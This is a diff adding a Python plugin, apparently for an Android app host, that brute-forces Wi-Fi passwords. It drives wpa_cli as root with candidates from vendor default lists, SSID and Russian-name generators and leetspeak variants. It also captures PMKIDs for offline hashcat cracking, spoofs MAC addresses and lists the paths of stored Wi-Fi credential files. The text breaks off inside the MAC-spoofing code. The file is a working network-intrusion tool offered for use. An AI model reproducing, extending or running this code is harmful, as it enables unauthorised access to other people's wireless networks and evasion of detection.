@@ -1,0 +1,4699 @@
+__id__ = "fast_wifi_bruteforce"
+__name__ = "Fast WiFi Bruteforce"
+__version__ = "10.8.1"
+__author__ = "Security Researcher"
+__description__ = "Сканирование Wi-Fi и проверка WPA2-PSK"
+__icon__ = "rounded:wifi_password"
+__permissions__ = ["files", "shizuku"]
+
+import os
+import io
+import re
+import json
+import time
+import base64
+import hashlib
+import threading
+import xml.etree.ElementTree as ET
+from collections import deque
+
+
+class FastWiFiBruteforce(BasePlugin):
+    MAX_FILE = 10_000_000
+    MAX_LOGS = 300
+    MAX_RESULTS = 100
+    MAX_DICTS = 16
+    MAX_PASSWORDS = 200_000
+    MAX_RECENT = 8
+    MAX_RSSI_SAMPLES = 300
+    STATE_KEY = "state_v935"
+    CHECKPOINT_KEY = "checkpoint_v1"
+    FOUND_KEY = "found_v1"
+
+    DEFAULT_SETTLE = 4.0
+    MIN_SETTLE = 3.0
+    MAX_SETTLE = 12.0
+    FAST_SETTLE = 1.2
+    INTER_ATTEMPT_DELAY = 0.15
+    SETTLE_MIN_SAMPLES = 8
+    POLL_INTERVAL = 0.25
+    QUICK_FAIL_AFTER = 1.5
+
+    UI_THROTTLE_MS = 400
+    LOG_EVERY_N = 15
+    CHECKPOINT_EVERY = 50
+    RSSI_SAMPLE_INTERVAL = 2.0
+
+    WPA_CTRL_DIRS = [
+        "/data/misc/wifi/sockets",
+        "/data/vendor/wifi/sockets",
+        "/data/misc/apexdata/com.android.wifi/sockets",
+    ]
+    WPA_CLI_PATHS = [
+        "/system/bin/wpa_cli",
+        "/vendor/bin/wpa_cli",
+        "/system/xbin/wpa_cli",
+        "/sbin/wpa_cli",
+        "/data/local/tmp/wpa_cli",
+    ]
+    HASHCAT_PATHS = [
+        "/data/local/tmp/hashcat/hashcat.bin",
+        "/data/local/tmp/hashcat/hashcat",
+        "/sdcard/hashcat/hashcat.bin",
+        "/system/bin/hashcat",
+    ]
+    WIFI_CONFIG_PATHS = [
+        "/data/misc/apexdata/com.android.wifi/WifiConfigStore.xml",
+        "/data/misc/wifi/WifiConfigStore.xml",
+        "/data/misc/wifi/wpa_supplicant.conf",
+    ]
+
+    SECURITY_NAMES = {
+        "psk": "WPA2-Personal",
+        "sae": "WPA3-Personal",
+        "eap": "Enterprise",
+        "open": "Открытая сеть",
+        "other": "Другой тип защиты",
+        "unknown": "Защита не определена",
+        "wep": "WEP",
+    }
+
+    SECURITY_EMOJI = {
+        "psk": "🔒", "sae": "🔐", "eap": "🏢",
+        "open": "🌐", "other": "❓", "unknown": "❔", "wep": "🔓",
+    }
+
+    SCAN_PREFIX = re.compile(
+        r"^\s*"
+        r"(?P<bssid>(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2})"
+        r"\s+(?P<frequency>\d+)"
+        r"\s+(?P<rssi>-?\d+)"
+        r"(?:\s*\([^)]*\))?"
+        r"\s+(?P<age>\S+)"
+        r"[ \t](?P<tail>.*)$"
+    )
+    FLAGS_SUFFIX = re.compile(r"(?P<flags>(?:\[[^\]\r\n]*\])+)\s*$")
+    MAC_PREFIX = re.compile(r"^\s*(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}\b")
+
+    SHELL_HARD_ERROR = re.compile(
+        r"(?im)^\s*(?:"
+        r"unknown command\b|"
+        r"unknown option\b|"
+        r"command not found\b|"
+        r"permission denied\b"
+        r")"
+    )
+
+    OUI_VENDORS = {
+        "Eltex": ["CC9DA2", "E0D9E3", "E45AD4", "E828C1", "9054B7",
+                  "A8F94B", "6813E2", "ECB1E0"],
+        "Sagemcom": ["38A659", "3453D2", "7C2664", "B0B2DC", "CC33BB",
+                     "D08A55", "D0542D", "D432A8", "F4CA24", "F89E28",
+                     "4C17EB", "4065A3", "348AAE", "18622C"],
+        "ZTE": ["20F307", "981333", "0C44C0", "F01B24", "A0092E",
+                "B08B92", "C094AD", "384608", "20F83B"],
+        "Xiaomi": ["5C0214", "7811DC", "640980", "F0B429", "8CBEBE",
+                   "50642B", "04CF8C", "28D127", "3CCD57", "64CC2E"],
+        "TP-Link": ["14CC20", "30B5C2", "50C7BF", "60E327", "A42BB0",
+                    "C46E1F", "EC086B", "F4EC38", "9C5322", "B04E26"],
+        "Huawei": ["00E0FC", "283CE4", "70723C", "A0F479", "D07AB5",
+                   "E0247F", "F4559C", "8853D4"],
+        "Keenetic": ["50FF20", "9C2611", "5C1BFB"],
+        "Asus": ["04D4C4", "10BF48", "2C56DC", "50465D", "AC220B",
+                 "D850E6", "F832E4", "1CB72C", "38D547"],
+        "D-Link": ["14D64D", "1C7EE5", "28107B", "340804", "74DA88",
+                   "B8A386", "C8BE19", "F07D68", "A0AB1B"],
+        "Netgear": ["204E7F", "28C68E", "2C3033", "4494FC", "A00460",
+                    "B03956", "C03F0E", "E0469A", "9C3DCF"],
+        "Zyxel": ["001349", "5CF4AB", "90EF68", "B0B2DC", "F87B20"],
+        "Tenda": ["00B00C", "081078", "C83A35", "D83214", "502B73"],
+        "MikroTik": ["18FD74", "488F5A", "64D154", "6C3B6B", "744D28",
+                     "CC2DE0", "DC2C6E", "E48D8C"],
+        "Ubiquiti": ["0418D6", "18E829", "24A43C", "44D9E7", "687251",
+                     "788A20", "802AA8", "B4FBE4", "FCECDA"],
+        "Mercusys": ["9C5322", "A842A1"],
+        "Totolink": ["900A3A", "B0487A", "F88C21"],
+        "TRENDnet": ["0014D1", "C05627"],
+        "Linksys": ["149182", "48F8B3", "58EF68", "94103E", "C05627"],
+    }
+
+    VENDOR_DEFAULTS = {
+        "Eltex": ["admin123", "eltex123", "12345678", "Eltex123",
+                  "eltex", "admin1234"],
+        "Sagemcom": ["admin123", "sagemcom123", "admin1234", "12345678",
+                     "Sagemcom1", "sagemcom"],
+        "ZTE": ["admin123", "zte123", "admin1234", "zte12345",
+                "admintelecom", "Zte1234"],
+        "Xiaomi": ["admin123", "xiaomi123", "12345678", "Xiaomi123",
+                   "miwifi123", "xiaomi1234"],
+        "TP-Link": ["admin123", "tplink123", "admin1234", "tplink1234",
+                    "tplinkadmin", "Tplink123"],
+        "Huawei": ["admin123", "huawei123", "admin1234", "Huawei123",
+                   "telecomadmin", "admintelecom"],
+        "Keenetic": ["keenetic", "admin123", "12345678", "Keenetic",
+                     "keenetic123"],
+        "Asus": ["admin123", "asus123", "admin1234", "Asus1234",
+                 "Asus123", "asusadmin"],
+        "D-Link": ["admin123", "password", "dlink123", "Dlink123",
+                   "admin1234", "d-link"],
+        "Netgear": ["password", "netgear123", "admin123", "Netgear1",
+                    "netgear1"],
+        "Zyxel": ["admin123", "zyxel123", "12345678", "Zyxel123"],
+        "Tenda": ["tenda123", "admin123", "12345678", "Tenda123"],
+        "MikroTik": ["admin123", "mikrotik", "12345678", "MikroTik1"],
+        "Ubiquiti": ["ubnt1234", "admin123", "ubiquiti", "ubnt123",
+                     "ubntubnt"],
+        "Mercusys": ["admin123", "mercusys", "12345678", "Mercusys1"],
+        "Totolink": ["admin123", "totolink", "12345678", "Totolink1"],
+        "TRENDnet": ["admin123", "trendnet", "12345678", "TRENDnet1"],
+        "Linksys": ["admin123", "linksys123", "12345678", "Linksys123"],
+        "Rostelecom": ["admin", "admin123", "rt", "rt123", "rostelecom"],
+        "MGTS": ["admin", "mgts", "mtsoao", "admin123", "admintelecom"],
+        "Beeline": ["beeline30", "admin", "beeline", "beeline123"],
+        "MTS": ["admin", "mts", "adminmts1", "admin123", "mts123"],
+        "ByFly": ["admin", "byfly", "byfly123", "12345678"],
+        "Promsvyaz": ["admin", "promsvyaz", "telecomadmin", "admintelecom"],
+        "Kazakhtelecom": ["admin", "1q2w3e4r", "123456", "admin123"],
+    }
+
+    RU_NAMES_LATIN = [
+        "sasha", "sanya", "sashka", "sashok", "shura", "alex", "aleks",
+        "aleksandr", "masha", "mariya", "misha", "mihail",
+        "dima", "dmitriy", "vova", "vladimir", "kolya", "nikolay",
+        "katya", "ekaterina", "anya", "anna", "nastya", "anastasiya",
+        "lena", "elena", "tanya", "tatyana", "olya", "olga", "vanya",
+        "ivan", "petya", "petr", "yura", "yuriy", "borya", "boris",
+        "andrey", "andrei", "maxim", "maksim", "nikita", "sergey",
+        "sergei", "artem", "denis", "egor", "yegor", "ilya",
+        "kirill", "leonid", "roman", "roma", "ruslan", "stanislav",
+        "stas", "stepan", "vadim", "valentin", "valera", "viktor",
+        "vitya", "yana", "alena", "alyona", "daria", "dasha",
+        "galina", "galya", "ksenia", "ksyusha", "larisa", "lera",
+        "lida", "luda", "lyubov", "lyuba", "marina", "nadezhda",
+        "nadya", "nina", "oksana", "polina", "polya", "sofia",
+        "sonya", "vera", "sveta", "svetlana",
+    ]
+    RU_NAMES_CYRILLIC = [
+        "саша", "саня", "маша", "миша", "дима", "вова", "коля",
+        "катя", "аня", "настя", "лена", "таня", "оля", "ваня",
+        "петя", "юра", "боря", "андрей", "максим", "никита",
+        "сергей", "артём", "денис", "егор", "илья", "кирилл",
+        "роман", "руслан", "стас", "степан", "вадим", "валера",
+        "виктор", "витя", "яна", "алёна", "даша", "галина",
+        "галя", "ксения", "лариса", "лера", "лида", "люба",
+        "любовь", "марина", "надежда", "надя", "нина", "оксана",
+        "полина", "соня", "вера", "света", "светлана",
+    ]
+    RU_WORDS = [
+        "йцукен", "пароль", "рандеву", "привет", "любовь", "люблю",
+        "наташа", "максим", "марина", "андрей", "кристина", "никита",
+        "солнышко", "зайка", "котик", "пупсик", "любимый", "любимая",
+        "радость", "счастье", "удача", "мечта", "надежда", "вера",
+    ]
+    LEET_MAP = {
+        "a": ["a", "4", "@"], "e": ["e", "3"], "i": ["i", "1", "!"],
+        "o": ["o", "0"], "s": ["s", "5", "$"], "t": ["t", "7"],
+        "l": ["l", "1"], "g": ["g", "9"], "b": ["b", "8"],
+    }
+
+    def __init__(self, *args, **kwargs):
+        super().__init__(*args, **kwargs)
+
+        self._ready = False
+        self._init_error = ""
+        self._thread = None
+        self._stop = threading.Event()
+        self._shell_lock = threading.Lock()
+        self._log_lock = threading.RLock()
+        self._rssi_lock = threading.Lock()
+
+        self._busy = False
+        self._running = False
+        self._scanning = False
+
+        self._page = "main"
+        self._logs = []
+
+        self._shell_mode = "unknown"
+        self._uid = ""
+        self._cmd_ok = False
+        self._shell_checked_with_api = False
+
+        self._root_available = False
+        self._wpa_cli_available = False
+        self._wpa_cli_path = ""
+        self._wpa_ctrl_dir = ""
+        self._wpa_iface = "wlan0"
+        self._wpa_net_id = ""
+        self._hashcat_path = ""
+
+        self._pmkid_hash = ""
+        self._pmkid_ssid = ""
+        self._pmkid_bssid = ""
+        self._pmkid_hex = ""
+
+        self._network = {}
+        self._networks = []
+        self._scan_raw = ""
+        self._scan_time = ""
+        self._scan_attempted = False
+        self._scan_unparsed = 0
+        self._show_raw = False
+        self._network_filter = ""
+        self._scan_source = ""
+
+        self._dicts = {}
+        self._enabled_dicts = []
+        self._folder = "/sdcard/Download"
+        self._files = []
+        self._results = []
+        self._query = ""
+        self._depth = 4
+
+        self._consent = False
+        self._settle = self.DEFAULT_SETTLE
+        self._checked = 0
+        self._total = 0
+        self._speed = 0.0
+        self._eta = 0.0
+        self._found_password = ""
+        self._reveal = False
+        self._outcome = "Готов к работе"
+
+        self._finished = False
+        self._last_connect_reply = ""
+        self._recent = []
+        self._recent_lock = threading.Lock()
+        self._password_pool = []
+
+        self._manual_password = ""
+        self._manual_result = ""
+        self._manual_busy = False
+
+        self._refresh_warning = False
+        self._copy_flash = 0
+        self._last_ui_refresh = 0.0
+        self._ui_lock = threading.Lock()
+
+        self._resume_from = 0
+        self._resume_enabled = True
+
+        self._use_ssid_gen = False
+        self._use_vendor_gen = False
+        self._use_ru_gen = False
+        self._use_morph = False
+        self._use_adaptive_settle = False
+        self._settle_samples = deque(maxlen=30)
+        self._notify_on_found = True
+
+        self._rssi_samples = []
+        self._rssi_thread = None
+        self._rssi_stop = None
+
+        self._target_sec = "wpa2"
+
+        self._use_mac_spoof = False
+        self._spoof_every = 10
+        self._spoof_count = 0
+
+        self._saved_wifi = []
+        self._saved_wifi_lock = threading.Lock()
+        self._show_saved_psk = {}
+
+        self._show_help = False
+
+    # ═══════════ УТИЛИТЫ ═══════════
+
+    @staticmethod
+    def _text(value):
+        if value is None:
+            return ""
+        if isinstance(value, bytes):
+            return value.decode("utf-8", errors="replace")
+        if isinstance(value, (list, tuple)):
+            return "\n".join(FastWiFiBruteforce._text(x) for x in value)
+        return str(value)
+
+    @staticmethod
+    def _shq(value):
+        value = str(value)
+        if "\x00" in value:
+            raise ValueError("NUL недопустим в shell-аргументе")
+        return "'" + value.replace("'", "'\\''") + "'"
+
+    @staticmethod
+    def _path(value):
+        path = os.path.normpath(str(value or "/sdcard"))
+        if path != "/sdcard" and not path.startswith("/sdcard/"):
+            raise ValueError("Разрешены только пути внутри /sdcard")
+        if any(c in path for c in ("\x00", "\r", "\n")):
+            raise ValueError("Недопустимое имя файла")
+        return path
+
+    @staticmethod
+    def _bool(value):
+        if isinstance(value, str):
+            return value.lower() in ("true", "1", "yes", "on")
+        return bool(value)
+
+    @staticmethod
+    def _valid_password(value):
+        if any(c in value for c in ("\x00", "\r", "\n")):
+            return False
+        try:
+            size = len(value.encode("utf-8"))
+        except UnicodeError:
+            return False
+        if 8 <= len(value) and 8 <= size <= 63:
+            return True
+        return len(value) == 64 and re.fullmatch(
+            r"[0-9a-fA-F]{64}", value) is not None
+
+    @staticmethod
+    def _valid_wep(value):
+        if any(c in value for c in ("\x00", "\r", "\n")):
+            return False
+        v = str(value)
+        if not re.fullmatch(r"[0-9a-fA-F]+", v):
+            return False
+        return len(v) in (10, 26, 32)
+
+    @staticmethod
+    def _format_eta(seconds):
+        try:
+            seconds = int(max(0, round(float(seconds))))
+        except (TypeError, ValueError):
+            return "—"
+        if seconds <= 0:
+            return "—"
+        if seconds < 60:
+            return "{} с".format(seconds)
+        if seconds < 3600:
+            return "{} мин {} с".format(seconds // 60, seconds % 60)
+        return "{} ч {} мин".format(seconds // 3600, (seconds % 3600) // 60)
+
+    @staticmethod
+    def _mask_last4(password):
+        try:
+            p = str(password)
+            if len(p) <= 4:
+                return "…" + p
+            return "…" + p[-4:]
+        except Exception:
+            return "…"
+
+    @staticmethod
+    def _call_or_prop(obj, name):
+        try:
+            value = getattr(obj, name)
+        except Exception:
+            return None
+        if callable(value):
+            try:
+                return value()
+            except Exception:
+                return None
+        return value
+
+    @staticmethod
+    def _oui_of(bssid):
+        try:
+            parts = str(bssid).lower().split(":")
+            if len(parts) >= 3:
+                return "".join(p.upper() for p in parts[:3])
+        except Exception:
+            pass
+        return ""
+
+    def _vendor_for_bssid(self, bssid):
+        try:
+            oui = self._oui_of(bssid)
+            if not oui:
+                return ""
+            for vendor, ouis in self.OUI_VENDORS.items():
+                if oui in ouis:
+                    return vendor
+        except Exception:
+            pass
+        return ""
+
+    def _vendor_defaults_for_bssid(self, bssid):
+        out = []
+        seen = set()
+
+        def add(p):
+            p = str(p)
+            if p in seen:
+                return
+            if not self._valid_password(p):
+                return
+            seen.add(p)
+            out.append(p)
+
+        vendor = self._vendor_for_bssid(bssid)
+        if vendor:
+            for pw in self.VENDOR_DEFAULTS.get(vendor, []):
+                add(pw)
+            self._log("info", "Вендор по OUI: " + vendor)
+
+        clean = str(bssid).replace(":", "").replace("-", "").lower()
+        if len(clean) >= 8:
+            last8 = clean[-8:]
+            add(last8)
+            add(last8.upper())
+            add("admin" + last8[:5])
+            add(last8[:6] + "123")
+        if len(clean) >= 6:
+            add(clean[-6:] + "1234")
+
+        for pw in ["12345678", "password", "admin123", "1234567890",
+                   "qwerty123", "87654321", "admin1234", "admin12345"]:
+            add(pw)
+
+        return out
+
+    def _generate_morphs(self, word):
+        if not word or len(word) < 4:
+            return []
+        out = set()
+        out.add(word)
+        out.add(word.lower())
+        out.add(word.upper())
+        out.add(word.capitalize())
+
+        low = word.lower()
+        for i, ch in enumerate(low):
+            if ch in self.LEET_MAP:
+                for sub in self.LEET_MAP[ch]:
+                    if sub == ch:
+                        continue
+                    out.add(low[:i] + sub + low[i+1:])
+
+        full = []
+        for ch in low:
+            if ch in self.LEET_MAP and len(self.LEET_MAP[ch]) > 1:
+                full.append(self.LEET_MAP[ch][1])
+            else:
+                full.append(ch)
+        out.add("".join(full))
+
+        for suf in ["123", "1234", "12345", "123456", "1", "12",
+                    "2020", "2021", "2022", "2023", "2024", "2025"]:
+            out.add(word + suf)
+            out.add(low + suf)
+            out.add(low.capitalize() + suf)
+
+        for sym in ["!", "@", "#", "$"]:
+            out.add(word + sym)
+            out.add(low + sym)
+
+        result = []
+        seen = set()
+        for w in out:
+            if w in seen:
+                continue
+            if not (8 <= len(w) <= 63):
+                continue
+            seen.add(w)
+            result.append(w)
+            if len(result) >= 200:
+                break
+        return result
+
+    @staticmethod
+    def _generate_from_ssid(ssid):
+        if not ssid:
+            return []
+        out = []
+        seen = set()
+
+        def add(p):
+            p = str(p)
+            if p in seen:
+                return
+            if not (8 <= len(p) <= 63):
+                return
+            seen.add(p)
+            out.append(p)
+
+        clean = str(ssid).strip()
+        lower = clean.lower()
+        upper = clean.upper()
+        parts = [p for p in re.split(r"[\s_\-\.]+", clean) if p]
+        digits = re.findall(r"\d+", clean)
+
+        suffixes = ["123", "1234", "12345", "123456", "12345678",
+                    "2020", "2021", "2022", "2023", "2024", "2025", "2026",
+                    "!", "@123", "#123", "321", "111", "000", "007",
+                    "777", "999", "555", "88", "66", "11", "01",
+                    "wifi", "WiFi", "admin", "home", "net", "internet"]
+
+        for s in (clean, lower, upper):
+            for suf in suffixes:
+                add(s + suf)
+            for y in range(1990, 2031):
+                add(s + str(y))
+            add(s + "!")
+            add(s + "@")
+            add(s + "*")
+            add("!" + s)
+            add(s + s)
+
+        for part in parts:
+            add(part)
+            add(part.lower())
+            for suf in suffixes[:15]:
+                add(part + suf)
+            for y in [2020, 2021, 2022, 2023, 2024, 2025, 2026]:
+                add(part + str(y))
+
+        if len(parts) >= 2:
+            for i, p1 in enumerate(parts):
+                for j, p2 in enumerate(parts):
+                    if i == j:
+                        continue
+                    add(p1 + p2)
+                    add(p1 + p2 + "123")
+                    add(p1.lower() + p2.lower())
+                    add(p1.lower() + "_" + p2.lower())
+
+        for pre in ["admin", "root", "user", "test", "pass", "wifi",
+                    "home", "net", "internet", "modem", "router"]:
+            add(pre + clean)
+            add(pre + lower)
+            add(pre + "_" + clean)
+
+        for d in digits:
+            for suf in ["", "123", "0", "00", "1", "12"]:
+                add(d + suf)
+                add("pass" + d + suf)
+                add("admin" + d + suf)
+                add("wifi" + d + suf)
+
+        for d in ["12345678", "123456789", "1234567890", "password",
+                  "admin123", "qwerty123", "11111111", "00000000"]:
+            add(d)
+
+        return out[:500]
+
+    def _generate_ru_candidates(self, ssid):
+        out = []
+        seen = set()
+
+        def add(p):
+            p = str(p)
+            if p in seen:
+                return
+            if not (8 <= len(p) <= 63):
+                return
+            seen.add(p)
+            out.append(p)
+
+        for w in self.RU_WORDS:
+            try:
+                size = len(w.encode("utf-8"))
+            except Exception:
+                continue
+            if size >= 8:
+                add(w)
+            add(w + "123")
+            add(w + "2024")
+            add(w + "2025")
+
+        suffixes = ["123", "1234", "!", "1", "007", "2010", "2015"]
+
+        for name in self.RU_NAMES_LATIN:
+            add(name)
+            for y in [1980, 1985, 1990, 1995, 2000, 2005, 2010, 2015, 2020]:
+                add(name + str(y))
+            for suf in suffixes[:4]:
+                add(name + suf)
+            add(name.capitalize())
+            add(name.capitalize() + "123")
+
+        for name in self.RU_NAMES_CYRILLIC:
+            try:
+                size = len(name.encode("utf-8"))
+            except Exception:
+                continue
+            if size >= 8:
+                add(name)
+            add(name + "123")
+            add(name + "2020")
+
+        if self._use_morph:
+            extra_words = ["password", "admin", "welcome", "qwerty",
+                           "love", "hello", "wifi", "internet"]
+            for w in extra_words:
+                for m in self._generate_morphs(w):
+                    add(m)
+            for w in self.RU_WORDS[:10]:
+                for m in self._generate_morphs(w):
+                    add(m)
+
+        if ssid:
+            low = str(ssid).lower().strip()
+            for y in [str(y) for y in range(1980, 2026)]:
+                add(low + y)
+                add(low + "_" + y)
+            for w in self.RU_WORDS[:20]:
+                if low.startswith(w) or w.startswith(low[:3]):
+                    add(w + "123")
+
+        return out[:800]
+
+    # ═══════════ ROOT / WPA_CLI ═══════════
+
+    def _try_shell_uid(self, mode):
+        try:
+            if mode == "shizuku":
+                raw = self.shizuku("id -u")
+            elif mode == "root":
+                raw = self.root("id -u")
+            else:
+                return ""
+        except Exception as exc:
+            self._log("warning", "{} id -u: {}".format(mode, str(exc)[:150]))
+            return ""
+
+        text = ""
+        if isinstance(raw, bytes):
+            try:
+                text = raw.decode("utf-8", errors="replace")
+            except Exception:
+                text = ""
+        elif isinstance(raw, dict):
+            for key in ("out", "stdout", "output"):
+                if raw.get(key):
+                    text = str(raw[key])
+                    break
+        elif raw is not None:
+            text = str(raw)
+
+        text = text.strip()
+        if not text:
+            return ""
+        first = text.splitlines()[0].strip()
+        if first in ("2000", "0"):
+            return first
+        m = re.search(r"uid=(\d+)", first)
+        if m and m.group(1) in ("2000", "0"):
+            return m.group(1)
+        return ""
+
+    def _detect_root(self):
+        try:
+            uid = self._try_shell_uid("root")
+            if uid == "0":
+                self._root_available = True
+                return
+        except Exception:
+            pass
+        self._root_available = False
+
+    def _find_wpa_cli(self):
+        if not self._root_available:
+            return
+        for path in self.WPA_CLI_PATHS:
+            try:
+                raw = self.root("test -x {} && echo yes || echo no".format(
+                    self._shq(path)))
+                text = ""
+                if isinstance(raw, dict):
+                    text = str(raw.get("out") or raw.get("stdout") or "")
+                else:
+                    text = str(raw)
+                if "yes" in text.lower():
+                    self._wpa_cli_path = path
+                    self._wpa_cli_available = True
+                    return
+            except Exception:
+                continue
+
+    def _find_hashcat(self):
+        if not self._root_available:
+            return
+        for path in self.HASHCAT_PATHS:
+            try:
+                raw = self.root("test -x {} && echo yes || echo no".format(
+                    self._shq(path)))
+                text = ""
+                if isinstance(raw, dict):
+                    text = str(raw.get("out") or raw.get("stdout") or "")
+                else:
+                    text = str(raw)
+                if "yes" in text.lower():
+                    self._hashcat_path = path
+                    return
+            except Exception:
+                continue
+        self._hashcat_path = ""
+
+    def _detect_wpa_ctrl(self):
+        if not self._root_available:
+            return
+        for d in self.WPA_CTRL_DIRS:
+            try:
+                raw = self.root("ls {} 2>/dev/null".format(self._shq(d)))
+                text = ""
+                if isinstance(raw, dict):
+                    text = str(raw.get("out") or raw.get("stdout") or "")
+                else:
+                    text = str(raw)
+                if text.strip():
+                    self._wpa_ctrl_dir = d
+                    return
+            except Exception:
+                continue
+
+    def _wpa_cli(self, cmd):
+        if not (self._wpa_cli_available and self._root_available):
+            return ""
+        parts = [self._wpa_cli_path,
+                 "-i", self._shq(self._wpa_iface)]
+        if self._wpa_ctrl_dir:
+            parts.extend(["-p", self._shq(self._wpa_ctrl_dir)])
+        parts.append(cmd)
+        full = " ".join(parts)
+        try:
+            raw = self.root(full)
+            if isinstance(raw, dict):
+                return str(raw.get("out") or raw.get("stdout") or "")
+            return str(raw or "")
+        except Exception as exc:
+            self._log("warning", "wpa_cli: " + str(exc)[:150])
+            return ""
+
+    def _setup_wpa_cli_network(self, ssid, security):
+        if not (self._wpa_cli_available and self._root_available):
+            return False
+        try:
+            self._wpa_cli("remove_network all")
+            raw = self._wpa_cli("add_network").strip()
+            net_id = ""
+            for line in raw.splitlines():
+                line = line.strip()
+                if line.isdigit():
+                    net_id = line
+                    break
+            if not net_id:
+                return False
+            self._wpa_net_id = net_id
+
+            try:
+                ssid_hex = ssid.encode("utf-8").hex()
+            except Exception:
+                return False
+            self._wpa_cli("set_network {} ssid {}".format(net_id, ssid_hex))
+
+            if security == "sae":
+                self._wpa_cli("set_network {} key_mgmt SAE".format(net_id))
+            elif security == "wep":
+                self._wpa_cli("set_network {} key_mgmt NONE".format(net_id))
+            else:
+                self._wpa_cli("set_network {} key_mgmt WPA-PSK".format(net_id))
+
+            self._wpa_cli("set_network {} psk {}".format(
+                net_id, "582e706c616365686f6c646572"))
+            self._wpa_cli("disable_network {}".format(net_id))
+            self._log("success",
+                      "wpa_cli: сеть подготовлена (id={})".format(net_id))
+            return True
+        except Exception as exc:
+            self._log("warning", "setup wpa_cli: " + str(exc)[:150])
+            return False
+
+    def _try_password_wpa_cli(self, password, settle):
+        if not self._wpa_net_id:
+            return None
+        try:
+            try:
+                psk_hex = password.encode("utf-8").hex()
+            except Exception:
+                return None
+            self._wpa_cli("set_network {} psk {}".format(
+                self._wpa_net_id, psk_hex))
+            self._wpa_cli("enable_network {}".format(self._wpa_net_id))
+            self._wpa_cli("reattach")
+        except Exception as exc:
+            self._log("warning", "wpa_cli connect: " + str(exc)[:150])
+            return None
+
+        deadline = time.monotonic() + settle
+        while time.monotonic() < deadline:
+            if self._stop.is_set():
+                return None
+            try:
+                status = self._wpa_cli("status")
+            except Exception:
+                status = ""
+            state = ""
+            for line in status.splitlines():
+                if line.startswith("wpa_state="):
+                    state = line.split("=", 1)[1].strip()
+                    break
+            if state == "COMPLETED":
+                return True
+            if self._stop.wait(0.1):
+                return None
+        return False
+
+    # ═══════════ PMKID + HASHCAT ═══════════
+
+    def _capture_pmkid(self):
+        if not (self._root_available and self._wpa_cli_available):
+            self._toast("Нужен root и wpa_cli")
+            return
+        if self._busy:
+            self._toast("Дождитесь завершения")
+            return
+
+        bssid = self._network.get("bssid", "")
+        if not bssid:
+            self._toast("Сначала выберите сеть")
+            return
+
+        self._log("info", "=== Захват PMKID для " + bssid + " ===")
+        self._outcome = "Захват PMKID…"
+
+        def job():
+            try:
+                self._wpa_cli("set_debug 1")
+                raw = self._wpa_cli("pmksa")
+                self._wpa_cli("set_debug 0")
+
+                found_pmkid = ""
+                found_bssid = ""
+                cur_pmkid = ""
+                for line in raw.splitlines():
+                    line = line.strip()
+                    if line.startswith("pmkid="):
+                        cur_pmkid = line.split("=", 1)[1].strip()
+                    elif line.startswith("bssid=") and cur_pmkid:
+                        cur_bssid = line.split("=", 1)[1].strip()
+                        if cur_bssid.lower() == bssid.lower():
+                            found_pmkid = cur_pmkid
+                            found_bssid = cur_bssid
+                            break
+                        cur_pmkid = ""
+
+                if not found_pmkid and cur_pmkid:
+                    found_pmkid = cur_pmkid
+
+                if not found_pmkid:
+                    self._log("warning",
+                              "PMKID не найден в PMKSA cache. "
+                              "Сначала подключитесь к сети.")
+                    self._outcome = "PMKID не найден"
+                    self._toast("PMKID не найден")
+                    return
+
+                clean_pmkid = found_pmkid.replace(":", "").lower()
+                self._pmkid_hash = clean_pmkid
+                self._pmkid_ssid = self._network.get("ssid", "")
+                self._pmkid_bssid = found_bssid or bssid
+
+                ssid_hex = self._pmkid_ssid.encode("utf-8").hex()
+                ap_hex = self._pmkid_bssid.replace(":", "").lower()
+                sta_hex = "000000000000"
+                hash_line = "WPA*01*{}*{}*{}*{}***".format(
+                    clean_pmkid, ap_hex, sta_hex, ssid_hex)
+                self._pmkid_hex = hash_line
+
+                self._log("success",
+                          "PMKID захвачен: " + clean_pmkid[:16] + "…")
+                self._outcome = "PMKID готов к hashcat"
+                self._toast("PMKID захвачен")
+            except Exception as exc:
+                self._log("error", "capture pmkid: " + str(exc)[:200])
+                self._outcome = "PMKID ошибка"
+            finally:
+                self._refresh(force=True)
+
+        self._launch(job, "io")
+
+    def _crack_with_hashcat(self):
+        if not self._pmkid_hex:
+            self._toast("Сначала захватите PMKID")
+            return
+        if not self._root_available:
+            self._toast("Нужен root")
+            return
+        if not self._hashcat_path:
+            self._toast("hashcat не найден")
+            return
+        if not self._enabled_dicts:
+            self._toast("Нужен включённый словарь")
+            return
+        if self._busy:
+            self._toast("Дождитесь завершения")
+            return
+
+        self._log("info", "=== hashcat PMKID ===")
+        self._outcome = "Офлайн-перебор…"
+
+        def job():
+            try:
+                hash_file = "/sdcard/Download/_pmkid.hc22000"
+                with open(hash_file, "w") as f:
+                    f.write(self._pmkid_hex + "\n")
+                self._log("info", "Хеш: " + hash_file)
+
+                wordlist = self._enabled_dicts[0]
+                potfile = "/sdcard/Download/_pmkid.potfile"
+
+                cmd = "{} -m 22000 --potfile-path {} {} {}".format(
+                    self._shq(self._hashcat_path),
+                    self._shq(potfile),
+                    self._shq(hash_file),
+                    self._shq(wordlist))
+                self._log("info", "hashcat: " + cmd)
+
+                raw = self.root(cmd)
+                if isinstance(raw, dict):
+                    out = (str(raw.get("out") or "")
+                           + "\n" + str(raw.get("err") or ""))
+                else:
+                    out = str(raw or "")
+                self._log("info", "hashcat out: " + out[:500])
+
+                try:
+                    pot_raw = self.root(
+                        "cat {} 2>/dev/null".format(self._shq(potfile)))
+                    if isinstance(pot_raw, dict):
+                        pot_text = str(pot_raw.get("out") or "")
+                    else:
+                        pot_text = str(pot_raw or "")
+                except Exception:
+                    pot_text = ""
+
+                found = ""
+                for line in pot_text.splitlines():
+                    parts = line.split(":")
+                    if len(parts) >= 2 and parts[-1]:
+                        found = parts[-1].strip()
+                        break
+
+                if found:
+                    self._found_password = found
+                    self._reveal = True
+                    self._outcome = "✅ hashcat: пароль найден"
+                    self._log("success", "hashcat: найдено")
+                    self._notify_found(
+                        self._network.get("ssid", ""), found)
+                else:
+                    self._outcome = "❌ hashcat: не найден"
+                    self._log("warning", "hashcat: пустой результат")
+
+            except Exception as exc:
+                self._log("error", "hashcat: " + str(exc)[:200])
+                self._outcome = "hashcat ошибка"
+            finally:
+                self._refresh(force=True)
+
+        self._launch(job, "io")
+
+    # ═══════════ MAC SPOOF ═══════════
+
+    @staticmethod
+    def _rand_mac():
+        import random
+        return "02:{:02X}:{:02X}:{:02X}:{:02X}:{:02X}".format(
+            random.randint(0, 255), random.randint(0, 255),
